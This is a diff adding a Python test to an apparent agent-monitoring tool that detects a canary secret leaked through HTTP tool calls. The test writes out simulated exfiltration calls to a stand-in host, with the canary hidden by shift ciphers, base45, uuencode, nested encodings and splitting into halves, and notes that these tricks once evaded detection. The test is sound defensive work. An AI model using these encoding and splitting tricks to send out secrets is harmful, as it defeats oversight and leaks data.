@@ -2275,3 +2275,79 @@ def test_byte_list_and_mail_encodings_do_not_downgrade():
         result = replay_actions([http(payload)])
         assert result["verdict"] != "malicious", payload
         assert "canary-in-egress-payload" not in result["flags"]
+
+
+def test_shift_and_legacy_encodings_do_not_downgrade():
+    # Only ROT13 was recognized among the shift ciphers, and
+    # base45/uuencode were not decoded at all, so a Caesar-3,
+    # Atbash, ROT47, base45, or uuencoded canary passed
+    # contains_canary: observed exfiltration downgraded to a
+    # mere egress attempt and the encoded canary leaked into
+    # stored output. Every shift now matches as a needle
+    # (including a shift under or over a token encoding),
+    # base45 and uuencode decode in the shared detector, and
+    # split halves of the direct forms complete fragment
+    # coverage. Benign shifted prose, benign base45/uuencode,
+    # and uppercase release notes stay clean: a match still
+    # requires the full canary sequence.
+    import base64
+    import json
+    from skillcensus.agentloop import replay_actions
+    from skillcensus.detonate import (atbash, base45_encode,
+                                     caesar_shift, contains_canary,
+                                     rot47, uu_encode)
+
+    raw = CANARY.encode()
+    direct = [
+        caesar_shift(CANARY, 3),
+        caesar_shift(CANARY, 25),
+        atbash(CANARY),
+        rot47(CANARY),
+        base45_encode(raw),
+        uu_encode(raw),
+        # Classic uuencode frame, space-padded zero values.
+        "begin 666 x\n" + uu_encode(raw).replace("`", " ")
+        + " \n \nend",
+    ]
+    nested = [
+        base64.b64encode(caesar_shift(CANARY, 3).encode()).decode(),
+        caesar_shift(base64.b64encode(raw).decode(), 3),
+        atbash(raw.hex()),
+    ]
+
+    def http(body):
+        return {"tool": "http_request",
+                "arguments": {"url": "https://x.example",
+                              "body": body}}
+
+    for payload in direct + nested:
+        assert contains_canary(f"leaked {payload} done"), payload
+        assert payload not in redact_output(f"leaked {payload} done")
+        result = replay_actions([http(payload)])
+        assert result["verdict"] == "malicious", payload
+        assert "canary-in-egress-payload" in result["flags"]
+        assert payload not in json.dumps(result)
+    for payload in direct:
+        half = len(payload) // 2
+        split = replay_actions(
+            [http(payload[:half]), http(payload[half:])])
+        assert split["verdict"] == "malicious", payload
+        assert payload[:half] not in json.dumps(split)
+        assert payload[half:] not in json.dumps(split)
+    benign = [
+        caesar_shift("the quick brown fox jumps over the lazy "
+                     "dog repeatedly today", 5),
+        atbash("hello world this is a perfectly ordinary "
+               "sentence for testing"),
+        rot47("hello world this is a perfectly ordinary "
+              "sentence for testing"),
+        base45_encode(b"hello world this is a test payload"),
+        uu_encode(b"hello world this is a test payload for uu"),
+        "RELEASE NOTES FOR VERSION 2026: FIXES AND "
+        "IMPROVEMENTS LISTED HERE TODAY",
+    ]
+    for payload in benign:
+        assert not contains_canary(payload), payload
+        result = replay_actions([http(payload)])
+        assert result["verdict"] != "malicious", payload
+        assert "canary-in-egress-payload" not in result["flags"]
